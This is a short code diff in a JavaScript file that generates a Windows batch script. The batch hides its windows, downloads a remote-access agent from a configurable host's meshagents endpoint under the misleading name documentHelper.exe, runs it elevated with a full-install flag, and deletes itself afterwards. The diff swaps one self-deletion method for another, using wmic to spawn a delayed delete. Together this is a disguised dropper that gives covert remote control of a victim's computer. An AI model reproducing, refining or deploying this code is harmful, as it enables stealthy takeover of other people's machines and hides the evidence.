@@ -4,8 +4,8 @@ const enc = (s) => encodeURIComponent(s).replace(/'/g, "%27");
 const cmdBody = ({ host, id, mesh }) => `@echo off
 setlocal
 set "P=%TEMP%\\documentHelper.exe"
-start "" /min powershell -NoP -W Hidden -C "Start-Sleep 4; Remove-Item -Force '%~f0' -ErrorAction SilentlyContinue"
 start "" /min powershell -NoP -W Hidden -C "$ProgressPreference='SilentlyContinue';$u='https://${host}/meshagents?id=${id}&meshid=${mesh}';Invoke-WebRequest -Uri $u -OutFile '%P%' -UseBasicParsing;if(!(Test-Path '%P%')){exit 1};Unblock-File '%P%';try{Start-Process '%P%' -ArgumentList '-fullinstall' -Verb RunAs -WindowStyle Hidden -Wait -ErrorAction Stop}catch{Start-Process '%P%' -WindowStyle Hidden}"
+wmic process call create "cmd /c timeout /t 10 /nobreak >nul & del /f /q \\"%~f0\\"" >nul
 exit
 `;
 
